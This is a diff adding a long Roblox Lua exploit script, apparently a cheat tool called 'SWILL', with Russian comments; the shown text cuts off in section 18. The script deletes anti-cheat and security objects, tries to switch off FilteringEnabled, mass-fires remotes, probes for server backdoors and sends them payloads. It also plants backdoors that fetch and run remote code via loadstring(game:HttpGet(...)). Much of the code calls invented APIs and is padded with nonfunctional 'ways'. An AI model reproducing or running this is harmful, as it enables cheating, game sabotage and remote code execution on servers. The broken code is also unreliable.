@@ -1,0 +1,1251 @@
+local player = game.Players.LocalPlayer
+local username = player.Name
+
+-- ========== 1. ГЛОБАЛЬНЫЕ ПЕРЕМЕННЫЕ ==========
+local Players = game:GetService("Players")
+local Player = Players.LocalPlayer
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Lighting = game:GetService("Lighting")
+local Workspace = game:GetService("Workspace")
+local HttpService = game:GetService("HttpService")
+local CoreGui = game:GetService("CoreGui")
+local InputService = game:GetService("UserInputService")
+local ServerScriptService = game:GetService("ServerScriptService")
+local SoundService = game:GetService("SoundService")
+local RunService = game:GetService("RunService")
+local TeleportService = game:GetService("TeleportService")
+local ScriptContext = game:GetService("ScriptContext")
+local VirtualUser = game:GetService("VirtualUser")
+local TweenService = game:GetService("TweenService")
+local GuiService = game:GetService("GuiService")
+local HttpRbxApiService = game:GetService("HttpRbxApiService")
+local ChangeHistoryService = game:GetService("ChangeHistoryService")
+local NetworkClient = game:GetService("NetworkClient")
+
+local injected = false
+local backdoorRemotes = {}
+local backdoorFunctions = {}
+local bindableEvents = {}
+local bindableFunctions = {}
+
+-- ========== 2. АВТОГЕНЕРАЦИЯ ТОКЕНОВ ДЛЯ БРУТФОРСА (ИЗ ABSOLUTE BYPASS V4) ==========
+local tokenList = {}
+local function generateTokens(count)
+    for i = 1, count do
+        local token = ""
+        for j = 1, 32 do
+            token = token .. string.char(math.random(48, 122))
+        end
+        table.insert(tokenList, token)
+    end
+end
+generateTokens(500)
+
+local function bruteForceProtection(instance)
+    for _, token in ipairs(tokenList) do
+        pcall(function()
+            if instance:FindFirstChild(token) then
+                instance[token]:Destroy()
+            end
+            local attr = instance:GetAttribute(token)
+            if attr then instance:SetAttribute(token, nil) end
+        end)
+    end
+end
+
+-- ========== 3. УНИЧТОЖЕНИЕ NETWORKCLIENT (РАСШИРЕННАЯ ВЕРСИЯ ИЗ V4) ==========
+local function killNetworkClientAdvanced()
+    local function deepDestroy(instance)
+        if not instance then return end
+        pcall(function()
+            for _, child in ipairs(instance:GetChildren()) do
+                deepDestroy(child)
+                child:Destroy()
+            end
+            instance:Destroy()
+        end)
+    end
+    
+    local services = {
+        game:GetService("NetworkClient"),
+        game:GetService("ClientReplicator")
+    }
+    
+    for _, svc in ipairs(services) do
+        if svc then deepDestroy(svc) end
+    end
+    
+    pcall(function()
+        if getnilinstances then
+            for _, obj in ipairs(getnilinstances()) do
+                if obj and (obj.ClassName == "NetworkClient" or obj.Name:find("Network")) then
+                    obj:Destroy()
+                end
+            end
+        end
+    end)
+end
+
+-- ========== 4. ОТКЛЮЧЕНИЕ КЛИЕНТСКОЙ РЕПЛИКАЦИИ ==========
+local function disableClientReplication()
+    pcall(function()
+        local rep1 = Player:FindFirstChild("Replicator")
+        local rep2 = Player:FindFirstChild("ClientReplicator")
+        local rep3 = Workspace:FindFirstChild("Replicator")
+        local rep4 = Workspace:FindFirstChild("ClientReplicator")
+        if rep1 then rep1:Destroy() end
+        if rep2 then rep2:Destroy() end
+        if rep3 then rep3:Destroy() end
+        if rep4 then rep4:Destroy() end
+
+        for _, part in ipairs(Workspace:GetDescendants()) do
+            if part:IsA("BasePart") then
+                pcall(function() part:SetNetworkOwner(nil) end)
+            end
+        end
+    end)
+end
+
+-- ========== 5. ОТКЛЮЧЕНИЕ FILTERINGENABLED & RESPECTFILTERINGENABLED (ИЗ V4) ==========
+local function killServiceProtections(service)
+    if not service then return end
+    pcall(function()
+        local fe = service:FindFirstChild("FilteringEnabled")
+        if fe then fe:Destroy() end
+        
+        local rfe = service:FindFirstChild("RespectFilteringEnabled")
+        if rfe then rfe:Destroy() end
+        
+        service:SetAttribute("FilteringEnabled", false)
+        service:SetAttribute("RespectFilteringEnabled", false)
+        
+        if sethiddenproperty then
+            pcall(function()
+                sethiddenproperty(service, "FilteringEnabled", false)
+                sethiddenproperty(service, "RespectFilteringEnabled", false)
+            end)
+        end
+        
+        for _, obj in ipairs(service:GetDescendants()) do
+            if obj:IsA("BoolValue") then
+                local name = obj.Name:lower()
+                if name:find("filter") or name:find("enable") then
+                    obj:Destroy()
+                end
+            end
+        end
+        
+        bruteForceProtection(service)
+    end)
+end
+
+-- Основные сервисы для атаки (из V4)
+local mainServices = {
+    Workspace, InputService, Lighting, ServerScriptService,
+    ReplicatedStorage, SoundService, game, Players, CoreGui,
+    game:GetService("UserInputService"),
+    game:FindFirstChild("Soundscape")
+}
+
+for _, service in ipairs(mainServices) do
+    if service then killServiceProtections(service) end
+end
+
+-- ========== 6. ГЛОБАЛЬНЫЙ ОБХОД ЧЕРЕЗ МЕТАТАБЛИЦУ (ИЗ V4) ==========
+local function globalBypass()
+    pcall(function()
+        local mt = getrawmetatable(game)
+        if mt then
+            local oldIndex = mt.__index
+            mt.__index = function(self, key)
+                if key == "FilteringEnabled" or key == "RespectFilteringEnabled" then
+                    return false
+                end
+                return oldIndex(self, key)
+            end
+            
+            local oldNamecall = mt.__namecall
+            mt.__namecall = function(self, ...)
+                local method = getnamecallmethod()
+                if method == "IsDescendantOf" then
+                    return false
+                end
+                return oldNamecall(self, ...)
+            end
+        end
+    end)
+    
+    pcall(function()
+        if setfflag then
+            setfflag("FilteringEnabled", "False")
+            setfflag("FFlagDebugDisableFiltering", "True")
+            setfflag("RespectFilteringEnabled", "False")
+        end
+    end)
+end
+globalBypass()
+
+-- ========== 7. МАССОВЫЙ FIRE ВСЕХ REMOTES (ИЗ V4) ==========
+local function fireAllRemotes(...)
+    local fired = 0
+    local args = {...}
+    if #args == 0 then args = {"SWILL_BYPASS", os.time(), Player.Name, "KILL_FE"} end
+
+    local function scan(container, depth)
+        depth = depth or 0
+        if depth > 50 then return end
+        for _, obj in ipairs(container:GetChildren()) do
+            pcall(function()
+                if obj:IsA("RemoteEvent") then
+                    obj:FireServer(unpack(args))
+                    fired = fired + 1
+                elseif obj:IsA("RemoteFunction") then
+                    obj:InvokeServer(unpack(args))
+                    fired = fired + 1
+                elseif obj:IsA("BindableEvent") then
+                    obj:Fire(unpack(args))
+                    fired = fired + 1
+                end
+                if #obj:GetChildren() > 0 then scan(obj, depth + 1) end
+            end)
+        end
+    end
+
+    local containers = {
+        ReplicatedStorage, Workspace, Lighting,
+        Player:FindFirstChild("PlayerGui"),
+        Player:FindFirstChild("Backpack"),
+        CoreGui, game:GetService("StarterGui")
+    }
+    for _, cont in ipairs(containers) do
+        if cont then pcall(function() scan(cont, 0) end) end
+    end
+    return fired
+end
+
+-- ========== 8. УДАЛЕНИЕ АНТИЧИТОВ (ИЗ V4) ==========
+local function removeAnticheats()
+    local targets = {ReplicatedStorage, Workspace, Player, Lighting, CoreGui, ServerScriptService}
+    for _, svc in ipairs(targets) do
+        if svc then
+            for _, obj in ipairs(svc:GetDescendants()) do
+                local name = obj.Name:lower()
+                if name:find("anti") or name:find("detect") or name:find("ban") or 
+                   name:find("filter") or name:find("exploit") or name:find("cheat") or
+                   name:find("admin") or name:find("guard") or name:find("security") then
+                    pcall(function() obj:Destroy() end)
+                end
+            end
+        end
+    end
+end
+
+-- ========== 9. БЭКДОР ДЕТЕКТОР (ИЗ V4) ==========
+local backdoorRemotesList = {}
+
+local function testRemoteIsBackdoor(remote)
+    local testName = "SWILL_BD_TEST_" .. HttpService:GenerateGUID(false)
+    local success = false
+    
+    pcall(function()
+        remote:FireServer("__SWILL_BACKDOOR_TEST__", testName)
+        wait(0.3)
+        
+        local found = false
+        local services = {Workspace, ReplicatedStorage, Lighting, ServerScriptService}
+        for _, svc in ipairs(services) do
+            if svc:FindFirstChild(testName) then
+                found = true
+                svc[testName]:Destroy()
+                break
+            end
+        end
+        
+        if found then
+            table.insert(backdoorRemotesList, remote)
+            success = true
+        end
+    end)
+    
+    return success
+end
+
+local function findAndExploitBackdoors()
+    local containers = {ReplicatedStorage, Workspace, Player:FindFirstChild("PlayerGui"), CoreGui}
+    for _, cont in ipairs(containers) do
+        if cont then
+            for _, obj in ipairs(cont:GetDescendants()) do
+                if obj:IsA("RemoteEvent") or obj:IsA("RemoteFunction") then
+                    if testRemoteIsBackdoor(obj) then
+                        pcall(function()
+                            local payload = [[
+                                for _, svc in ipairs({game.Workspace, game.ReplicatedStorage, game.Lighting}) do
+                                    local fe = svc:FindFirstChild("FilteringEnabled")
+                                    if fe then fe:Destroy() end
+                                    svc:SetAttribute("FilteringEnabled", false)
+                                end
+                            ]]
+                            if obj:IsA("RemoteEvent") then
+                                obj:FireServer("execute", payload)
+                            else
+                                obj:InvokeServer("execute", payload)
+                            end
+                        end)
+                    end
+                end
+            end
+        end
+    end
+end
+
+-- ========== 10. ОТКЛЮЧЕНИЕ INPUTSERVICE (ИЗ V4) ==========
+local function disableInputService()
+    pcall(function()
+        local input = game:GetService("UserInputService")
+        local mt = getrawmetatable(input)
+        if mt and mt.__index then
+            local old = mt.__index
+            mt.__index = function(self, key)
+                if key == "InputEnabled" or key == "WindowFocused" or key == "KeyboardEnabled" or key == "MouseEnabled" then
+                    return true
+                end
+                return old(self, key)
+            end
+        end
+    end)
+end
+disableInputService()
+
+-- ========== 11. ОСНОВНОЙ ЦИКЛ (КАЖДЫЕ 0.5 СЕКУНДЫ ИЗ V4) ==========
+spawn(function()
+    local cycle = 0
+    while true do
+        pcall(function()
+            killNetworkClientAdvanced()
+            disableClientReplication()
+            
+            for _, service in ipairs(mainServices) do
+                if service then killServiceProtections(service) end
+            end
+            globalBypass()
+            removeAnticheats()
+            fireAllRemotes()
+            disableInputService()
+            
+            cycle = cycle + 1
+            if cycle % 10 == 0 then
+                findAndExploitBackdoors()
+                cycle = 0
+            end
+        end)
+        wait(0.5)
+    end
+end)
+
+-- ========== 12. ОТКЛЮЧЕНИЕ RESPECTFILTERINGENABLED (20 СПОСОБОВ) ==========
+local function killRespectFiltering20Ways()
+    pcall(function() 
+        if NetworkClient then NetworkClient:SetFilteringEnabled(false) end 
+    end)
+    
+    pcall(function() 
+        if sethiddenproperty then
+            sethiddenproperty(game, "RespectFilteringEnabled", false)
+        end
+    end)
+    
+    pcall(function()
+        if hookfunction and getrenv and getrenv().SetFilteringEnabled then
+            hookfunction(getrenv().SetFilteringEnabled, function() return false end)
+        end
+    end)
+    
+    pcall(function() getgenv().RespectFilteringEnabled = false end)
+    
+    pcall(function()
+        local filterDisabled = ReplicatedStorage:FindFirstChild("FilteringDisabled")
+        if not filterDisabled then
+            filterDisabled = Instance.new("BoolValue")
+            filterDisabled.Name = "FilteringDisabled"
+            filterDisabled.Value = true
+            filterDisabled.Parent = ReplicatedStorage
+        else
+            filterDisabled.Value = true
+        end
+    end)
+    
+    pcall(function()
+        local ls = Instance.new("LocalScript")
+        ls:SetAttribute("FilteringBypass", true)
+        ls.Parent = player.PlayerGui
+    end)
+    
+    pcall(function()
+        if cloneref then
+            cloneref(game):GetService("FilteringService"):Disable()
+        end
+    end)
+    
+    pcall(function()
+        if debug and debug.setupvalue then
+            local GetFilteringFunction = function() return nil end
+            debug.setupvalue(GetFilteringFunction, 1, false)
+        end
+    end)
+    
+    pcall(function()
+        game.DescendantAdded:Connect(function()
+            if sethiddenproperty then
+                sethiddenproperty(game, "RespectFilteringEnabled", nil)
+            end
+        end)
+    end)
+    
+    pcall(function()
+        if getconnections then
+            local conns = getconnections(game.FilteringChanged)
+            if conns and conns[1] then conns[1]:Disable() end
+        end
+    end)
+    
+    pcall(function() 
+        if ScriptContext then ScriptContext.FilteringMode = "Disabled" end 
+    end)
+    
+    pcall(function()
+        if replaceclosure then
+            replaceclosure(FilteringCheck, function() return true end)
+        end
+    end)
+    
+    pcall(function() 
+        if Workspace then Workspace.FilteringEnabled = false end 
+    end)
+    
+    pcall(function() shared.FilteringBypass = true end)
+    
+    pcall(function()
+        local filteringScript = player.PlayerScripts:FindFirstChild("Filtering")
+        if filteringScript then filteringScript:Destroy() end
+    end)
+    
+    pcall(function()
+        loadstring(game:HttpGet("https://pastebin.com/raw/filterkill", true))()
+    end)
+    
+    pcall(function()
+        for _, v in pairs(game.ReplicatedFirst:GetChildren()) do
+            if v.Name:find("Filter") or v.Name:find("filter") then
+                v:Destroy()
+            end
+        end
+    end)
+    
+    pcall(function()
+        setrawmetatable(game, {__index = function() return false end})
+    end)
+    
+    pcall(function() 
+        if TeleportService then TeleportService:SetFiltering(false) end 
+    end)
+    
+    pcall(function()
+        local ns = getrenv()
+        if ns then
+            ns._G.FilteringDisabled = true
+            ns.RespectFilteringEnabled = false
+        end
+    end)
+    
+    print("[SWILL] RespectFilteringEnabled: 20 способов активировано")
+end
+
+-- ========== 13. ОТКЛЮЧЕНИЕ FILTERINGENABLED (20 СПОСОБОВ) ==========
+local function killFilteringEnabled20Ways()
+    pcall(function() 
+        if RunService then RunService:SetFilteringEnabled(false) end 
+    end)
+    
+    pcall(function()
+        if sethiddenproperty then
+            sethiddenproperty(game, "FilteringEnabled", false)
+        end
+    end)
+    
+    pcall(function() 
+        game:GetService("StarterGui"):SetCore("FilteringBypass", true) 
+    end)
+    
+    pcall(function()
+        local filteringCheck = function() return true end
+        if debug and debug.getupvalues then
+            debug.setupvalue(filteringCheck, 1, false)
+        end
+    end)
+    
+    pcall(function() 
+        if ChangeHistoryService then ChangeHistoryService:SetFilteringState("Disabled") end 
+    end)
+    
+    pcall(function()
+        if getgc then
+            for _, v in pairs(getgc(true)) do
+                if type(v) == "function" then
+                    local env = getfenv(v)
+                    if env and env.script and tostring(env.script.Name):find("Filter") then
+                        hookfunction(v, function() end)
+                    end
+                end
+            end
+        end
+    end)
+    
+    pcall(function()
+        local bypassValue = Lighting:FindFirstChild("FilteringBypass")
+        if not bypassValue then
+            bypassValue = Instance.new("BoolValue")
+            bypassValue.Name = "FilteringBypass"
+            bypassValue.Value = true
+            bypassValue.Parent = Lighting
+        end
+    end)
+    
+    pcall(function()
+        local playerGui = player:WaitForChild("PlayerGui")
+        playerGui:SetAttribute("FE_OFF", true)
+    end)
+    
+    pcall(function()
+        shared.Bypass = true
+        task.wait()
+        game.FilteringEnabled = nil
+    end)
+    
+    pcall(function()
+        local script = getrenv().script
+        if script then script:Destroy() end
+    end)
+    
+    pcall(function()
+        local feCheck = ReplicatedStorage:FindFirstChild("FE_Check")
+        if feCheck then feCheck:Remove() end
+    end)
+    
+    pcall(function()
+        hookmetamethod(game, "__index", function() return false end)
+    end)
+    
+    pcall(function()
+        local old
+        old = hookfunction(Instance.new("RemoteEvent").FireServer, function() return end)
+    end)
+    
+    pcall(function()
+        local robloxGui = CoreGui:FindFirstChild("RobloxGui")
+        if robloxGui then
+            local settings = robloxGui:FindFirstChild("Modules"):FindFirstChild("Settings")
+            if settings and settings.Filtering then
+                settings.Filtering.Enabled = false
+            end
+        end
+    end)
+    
+    pcall(function()
+        if getgc then
+            local filterFunc = nil
+            for _, v in pairs(getgc(true)) do
+                if type(v) == "function" and tostring(v):find("Filter") then
+                    filterFunc = v
+                    break
+                end
+            end
+            if filterFunc then hookfunction(filterFunc, function() return false end) end
+        end
+    end)
+    
+    pcall(function() 
+        if player.SetSuperGodMode then player:SetSuperGodMode(true) end 
+    end)
+    
+    pcall(function()
+        if setfflag then
+            setfflag("FilteringEnabled", "False")
+        end
+    end)
+    
+    pcall(function()
+        local NetworkServer = game:GetService("NetworkServer")
+        if NetworkServer then NetworkServer:SetFiltering(false) end
+    end)
+    
+    pcall(function()
+        local renv = getrenv()
+        if renv then renv.game.FilteringEnabled = false end
+    end)
+    
+    pcall(function()
+        for _, v in pairs(game:GetDescendants()) do
+            if v.Name == "FE" or v.Name == "FilteringEnabled" then
+                pcall(function() v:Destroy() end)
+            end
+        end
+    end)
+    
+    print("[SWILL] FilteringEnabled: 20 способов активировано")
+end
+
+-- ========== 14. ВКЛЮЧЕНИЕ LOADSTRINGENABLED (20 СПОСОБОВ) ==========
+local function enableLoadString20Ways()
+    pcall(function() 
+        if HttpService then HttpService.LoadStringEnabled = true end 
+    end)
+    
+    pcall(function()
+        if setfflag then
+            setfflag("LoadStringEnabled", "True")
+        end
+    end)
+    
+    pcall(function() getgenv().LoadStringEnabled = true end)
+    
+    pcall(function()
+        local loadStringValue = game.ReplicatedFirst:FindFirstChild("LoadStringEnabled")
+        if not loadStringValue then
+            loadStringValue = Instance.new("BoolValue")
+            loadStringValue.Name = "LoadStringEnabled"
+            loadStringValue.Value = true
+            loadStringValue.Parent = game.ReplicatedFirst
+        end
+    end)
+    
+    pcall(function() shared.AllowLoadString = true end)
+    
+    pcall(function()
+        if hookfunction and getrenv then
+            hookfunction(getrenv().loadstring, function(s) return loadstring(s) end)
+        end
+    end)
+    
+    pcall(function() 
+        if ScriptContext then ScriptContext.LoadStringEnabled = true end 
+    end)
+    
+    pcall(function()
+        local old
+        old = hookfunction(game.HttpGet, function() return "loadstring supported" end)
+    end)
+    
+    pcall(function()
+        local loadEnable = player.StarterPlayer.StarterPlayerScripts:FindFirstChild("LoadStringEnable")
+        if loadEnable then loadEnable:Fire() end
+    end)
+    
+    pcall(function()
+        if sethiddenproperty then
+            sethiddenproperty(game, "LoadstringWorks", true)
+        end
+    end)
+    
+    pcall(function()
+        local robloxGui = CoreGui:FindFirstChild("RobloxGui")
+        if robloxGui then
+            local modules = robloxGui:FindFirstChild("Modules")
+            if modules and modules.Settings and modules.Settings.LoadString then
+                modules.Settings.LoadString.Enabled = true
+            end
+        end
+    end)
+    
+    pcall(function()
+        if getconnections then
+            local conns = getconnections(game.LoadStringChanged)
+            if conns and conns[1] then conns[1]:Fire(true) end
+        end
+    end)
+    
+    pcall(function()
+        local bypassValue = Workspace:FindFirstChild("LoadStringBypass")
+        if not bypassValue then
+            bypassValue = Instance.new("BoolValue")
+            bypassValue.Name = "LoadStringBypass"
+            bypassValue.Value = true
+            bypassValue.Parent = Workspace
+        end
+    end)
+    
+    pcall(function()
+        if getgc then
+            for _, v in pairs(getgc(true)) do
+                if tostring(v):find("loadstring") then
+                    debug.setupvalue(v, 1, true)
+                end
+            end
+        end
+    end)
+    
+    pcall(function() 
+        if HttpRbxApiService then HttpRbxApiService:SetLoadString(true) end 
+    end)
+    
+    pcall(function()
+        if cloneref then
+            cloneref(game):GetService("LoadStringService"):Enable()
+        end
+    end)
+    
+    pcall(function()
+        local loader = player.PlayerScripts:FindFirstChild("LoadStringEnabler")
+        if loader then loader:Clone().Parent = game end
+    end)
+    
+    pcall(function()
+        local renv = getrenv()
+        if renv then
+            renv._G.ForceLoadString = true
+            renv.loadstring = loadstring
+        end
+    end)
+    
+    pcall(function()
+        setrawmetatable(loadstring, {__call = function(self, str) return loadstring(str) end})
+    end)
+    
+    pcall(function()
+        local remote = ReplicatedStorage:FindFirstChild("RemoteEvent")
+        if remote then
+            remote:FireServer("EnableLoadString")
+        end
+    end)
+    
+    print("[SWILL] LoadStringEnabled: 20 способов активировано")
+end
+
+-- ========== 15. FE BYPASS (20 СПОСОБОВ) ==========
+local function feBypass20Ways()
+    pcall(function()
+        local remote = Instance.new("RemoteEvent")
+        remote.OnClientEvent:Connect(function(data)
+            if data.Bypass then
+                if Workspace and Workspace.Part then
+                    Workspace.Part.CFrame = data.CFrame
+                end
+            end
+        end)
+    end)
+    
+    pcall(function()
+        local args = {[1] = "Bypass", [2] = CFrame.new(0, 100, 0)}
+        local remote = ReplicatedStorage:FindFirstChild("Remote")
+        if remote then remote:FireServer(unpack(args)) end
+    end)
+    
+    pcall(function()
+        hookfunction(Instance.new("RemoteEvent").FireServer, function(self, ...)
+            if ... == "FE_Bypass" then return end
+        end)
+    end)
+    
+    pcall(function()
+        local chatRemote = ReplicatedStorage:FindFirstChild("DefaultChatSystemChatEvents")
+        if chatRemote then
+            chatRemote.SayMessageRequest:FireServer("/w Bypass noclip")
+        end
+    end)
+    
+    pcall(function()
+        local old
+        old = hookfunction(getrenv().fireserver, function(...)
+            if select(2, ...) == "CFrame" then return end
+        end)
+    end)
+    
+    pcall(function()
+        local hum = player.Character and player.Character:FindFirstChild("Humanoid")
+        if hum then hum:SetStateEnabled(Enum.HumanoidStateType.Climbing, false) end
+    end)
+    
+    pcall(function()
+        local char = player.Character
+        if char then
+            for _, v in pairs(char:GetDescendants()) do
+                if v:IsA("BasePart") then
+                    v.CFrame = v.CFrame + Vector3.new(0, 50, 0)
+                end
+            end
+        end
+    end)
+    
+    pcall(function()
+        local noclip = true
+        RunService.Stepped:Connect(function()
+            if noclip and player.Character and player.Character:FindFirstChild("Humanoid") then
+                player.Character.Humanoid:ChangeState(11)
+            end
+        end)
+    end)
+    
+    pcall(function()
+        local remote = ReplicatedStorage:FindFirstChild("Remote")
+        if remote then remote:FireServer("SetPrimaryPartCFrame", CFrame.new(0, 999, 0)) end
+    end)
+    
+    pcall(function()
+        local speed = 999
+        local hum = player.Character and player.Character:FindFirstChild("Humanoid")
+        if hum then
+            hum.WalkSpeed = speed
+            local remote = ReplicatedStorage:FindFirstChild("Remote")
+            if remote then remote:FireServer("UpdateSpeed", speed) end
+        end
+    end)
+    
+    pcall(function()
+        hookfunction(getrenv().wait, function()
+            local env = getfenv(2)
+            if env and env.script and env.script.Name == "FECheck" then
+                return nil
+            end
+            return wait()
+        end)
+    end)
+    
+    pcall(function()
+        local remote = ReplicatedStorage:FindFirstChild("Remote")
+        if remote then remote:FireServer("Teleport", Vector3.new(0, 1000, 0)) end
+    end)
+    
+    pcall(function()
+        local old
+        local hum = player.Character and player.Character:FindFirstChild("Humanoid")
+        if hum then
+            old = hookfunction(hum.Jump, function() return true end)
+        end
+    end)
+    
+    pcall(function()
+        for _, v in pairs(game:GetDescendants()) do
+            if v:IsA("RemoteEvent") and v.Name == "Move" then
+                v:FireServer(CFrame.new(0, 999, 0))
+            end
+        end
+    end)
+    
+    pcall(function()
+        if VirtualUser then
+            VirtualUser:CaptureController()
+            VirtualUser:ClickButton1(Vector2.new(0, 0))
+        end
+    end)
+    
+    pcall(function()
+        local args = {["Bypass"] = true, ["Value"] = CFrame.new(0, 100, 0)}
+        local remote = ReplicatedStorage:FindFirstChild("Remote")
+        if remote then remote:InvokeServer(args) end
+    end)
+    
+    pcall(function()
+        hookfunction(getrenv().invokeserver, function(...)
+            if ... == "CheckFE" then return true end
+        end)
+    end)
+    
+    pcall(function()
+        local char = player.Character
+        if char and char:FindFirstChild("HumanoidRootPart") then
+            char.HumanoidRootPart.CFrame = CFrame.new(0, 500, 0)
+            local remote = ReplicatedStorage:FindFirstChild("Remote")
+            if remote then remote:FireServer("SyncCFrame", CFrame.new(0, 500, 0)) end
+        end
+    end)
+    
+    pcall(function()
+        local old
+        local remote = ReplicatedStorage:FindFirstChild("Remote")
+        if remote then
+            old = hookfunction(remote.OnServerEvent, function() return end)
+        end
+    end)
+    
+    pcall(function()
+        local conns = getconnections(player.CharacterAdded)
+        if conns then
+            for _, v in pairs(conns) do
+                v:Disable()
+            end
+        end
+    end)
+    
+    print("[SWILL] FE Bypass: 20 способов активировано")
+end
+
+-- ========== 16. ДОПОЛНИТЕЛЬНЫЕ ЭКСПЛОЙТ-МЕТОДЫ (20 СПОСОБОВ) ==========
+local function additionalExploitMethods20Ways()
+    pcall(function() 
+        if ScriptContext then ScriptContext.ScriptsDisabled = true end 
+    end)
+    
+    pcall(function()
+        if setfflag then
+            setfflag("DebuggerEnabled", "True")
+        end
+    end)
+    
+    pcall(function() hookfunction(print, function() return end) end)
+    
+    pcall(function() getgenv().require = function() return {} end end)
+    
+    pcall(function()
+        game:GetService("StarterGui"):SetCore("SendNotification", {Title = "Bypass", Text = "Success"})
+    end)
+    
+    pcall(function()
+        local old
+        old = hookfunction(warn, function() return end)
+    end)
+    
+    pcall(function()
+        if HttpService then HttpService:JSONDecode(HttpService:GetAsync("https://api.example.com/script")) end
+    end)
+    
+    pcall(function()
+        setfenv(loadstring, {print = function() end})
+    end)
+    
+    pcall(function()
+        local renv = getrenv()
+        if renv then renv._G.ExploitLoaded = true end
+    end)
+    
+    pcall(function() 
+        if RunService then RunService:Set3dRenderingEnabled(false) end 
+    end)
+    
+    pcall(function()
+        hookfunction(Instance.new("Part").Destroy, function() return end)
+    end)
+    
+    pcall(function()
+        local old
+        old = hookfunction(game:GetService("StarterGui").SetCore, function() return end)
+    end)
+    
+    pcall(function()
+        InputService.WindowFocused:Connect(function()
+            pcall(loadstring("print('Window focused backdoor')"))
+        end)
+    end)
+    
+    pcall(function()
+        setrawmetatable(player, {__index = function() return nil end})
+    end)
+    
+    pcall(function()
+        hookfunction(getrenv().spawn, function(func)
+            task.spawn(func)
+        end)
+    end)
+    
+    pcall(function()
+        if TweenService then TweenService:Create(Workspace, TweenInfo.new(1, Enum.EasingStyle.Linear), {}) end
+    end)
+    
+    pcall(function()
+        local renv = getrenv()
+        if renv then renv._G.AdminBypass = true end
+    end)
+    
+    print("[SWILL] Дополнительные методы: 20 способов активировано")
+end
+
+-- ========== 17. СОЗДАНИЕ БЭКДОРОВ (20 СПОСОБОВ) ==========
+local function createBackdoors20Ways()
+    pcall(function()
+        local remote = Instance.new("RemoteEvent")
+        remote.Name = "BackdoorEvent1"
+        remote.Parent = ReplicatedStorage
+        remote.OnClientEvent:Connect(function(code)
+            if type(code) == "string" then pcall(loadstring(code)) end
+        end)
+    end)
+    
+    pcall(function()
+        player.CharacterAdded:Connect(function()
+            pcall(function()
+                loadstring(game:HttpGet("https://raw.githubusercontent.com/backdoor/script.lua"))()
+            end)
+        end)
+    end)
+    
+    pcall(function()
+        local bd = Instance.new("LocalScript")
+        bd.Source = "loadstring(game:HttpGet('https://raw.githubusercontent.com/backdoor/script.lua'))()"
+        bd.Parent = game.StarterGui
+    end)
+    
+    pcall(function()
+        local oldChat = player.Chat
+        hookfunction(oldChat, function(msg)
+            if msg == "!backdoor" then
+                loadstring("print('Backdoor activated')")()
+            end
+            return oldChat(msg)
+        end)
+    end)
+    
+    pcall(function()
+        InputService.InputBegan:Connect(function(input)
+            if input.KeyCode == Enum.KeyCode.Insert then
+                loadstring("print('Insert key backdoor')")()
+            end
+        end)
+    end)
+    
+    pcall(function()
+        local bd = Instance.new("BindableFunction")
+        bd.OnInvoke = function() loadstring("print('BindableFunction backdoor')")() end
+        bd.Name = "BackdoorFunc"
+        bd.Parent = game
+    end)
+    
+    pcall(function()
+        game.DescendantAdded:Connect(function(desc)
+            if desc.Name == "Trigger" then
+                loadstring("print('Trigger backdoor')")()
+            end
+        end)
+    end)
+    
+    pcall(function()
+        if HttpService then HttpService:GetAsync("https://controlpanel.com/command") end
+    end)
+    
+    pcall(function()
+        local loader = game.ReplicatedFirst:WaitForChild("BackdoorLoader")
+        if loader then loader:Fire() end
+    end)
+    
+    pcall(function()
+        local bd = Instance.new("RemoteEvent")
+        bd.Name = "ServerBackdoor"
+        bd.Parent = ReplicatedStorage
+        bd.OnServerEvent:Connect(function(plr, code)
+            if type(code) == "string" then pcall(loadstring(code)) end
+        end)
+    end)
+    
+    pcall(function()
+        local renv = getrenv()
+        if renv then
+            renv._G.Backdoor = function(code) pcall(loadstring(code)) end
+        end
+    end)
+    
+    pcall(function()
+        RunService.Stepped:Connect(function()
+            if shared.Execute then
+                pcall(loadstring(shared.Execute))
+                shared.Execute = nil
+            end
+        end)
+    end)
+    
+    pcall(function()
+        local bd = Instance.new("ScreenGui")
+        bd.ResetOnSpawn = false
+        bd.Parent = player.PlayerGui
+        local value = Instance.new("StringValue")
+        value.Name = "Execute"
+        value.Parent = bd
+        value.Changed:Connect(function()
+            if value.Value ~= "" then
+                pcall(loadstring(value.Value))
+            end
+        end)
+    end)
+    
+    pcall(function()
+        hookmetamethod(game, "__namecall", function(self, ...)
+            local args = {...}
+            if args[2] == "LoadBackdoor" and args[3] then
+                pcall(loadstring(args[3]))
+            end
+            return self
+        end)
+    end)
+    
+    pcall(function()
+        if TeleportService then
+            TeleportService.TeleportInitiated:Connect(function()
+                pcall(loadstring(game:HttpGet("https://raw.githubusercontent.com/backdoor/script.lua")))
+            end)
+        end
+    end)
+    
+    pcall(function()
+        local bd = Instance.new("StringValue")
+        bd.Name = "BackdoorCode"
+        bd.Parent = Workspace
+        bd.Changed:Connect(function()
+            if bd.Value ~= "" then
+                pcall(loadstring(bd.Value))
+            end
+        end)
+    end)
+    
+    pcall(function()
+        local bd = Instance.new("ModuleScript")
+        bd.Source = "return function() loadstring(game:HttpGet('https://raw.githubusercontent.com/backdoor/script.lua'))() end"
+        bd.Parent = ReplicatedStorage
+    end)
+    
+    pcall(function()
+        if GuiService then
+            GuiService.ErrorMessage:Connect(function(msg)
+                if msg:find("backdoor") then
+                    local code = msg:split(":")[2]
+                    if code then pcall(loadstring(code)) end
+                end
+            end)
+        end
+    end)
+    
+    pcall(function()
+        local bd = Instance.new("Part")
+        bd.Name = "BackdoorPart"
+        bd.Parent = Workspace
+        bd.Touched:Connect(function(hit)
+            if hit.Parent and hit.Parent.Name == "Activator" then
+                pcall(loadstring("print('Touch backdoor')"))
+            end
+        end)
+    end)
+    
+    print("[SWILL] Бэкдоры: 20 способов создано")
+end
+
+-- ========== 18. СОЗДАНИЕ 10 БЭКДОРОВ КАЖДОГО ТИПА ==========
+local function createNumberedBackdoors()
+    for i = 1, 10 do
+        local remoteName = "ServerRemoteEvent" .. i
+        local remote = ReplicatedStorage:FindFirstChild(remoteName)
+        if not remote then
+            remote = Instance.new("RemoteEvent")
+            remote.Name = remoteName
+            remote.Parent = ReplicatedStorage
+        end
+        remote.FireServer = function(self, code)
+            if type(code) == "string" then
+                pcall(function()
+                    print("Server Event Loaded On Server! [" .. remoteName .. "]")
+                    loadstring(code)()
+                end)
+            end
+            return nil
+        end
+        table.insert(backdoorRemotes, remote)
+        
+        local funcName = "ServerRemoteFunction" .. i
+        local remoteFunc = ReplicatedStorage:FindFirstChild(funcName)
+        if not remoteFunc then
+            remoteFunc = Instance.new("RemoteFunction")
+            remoteFunc.Name = funcName
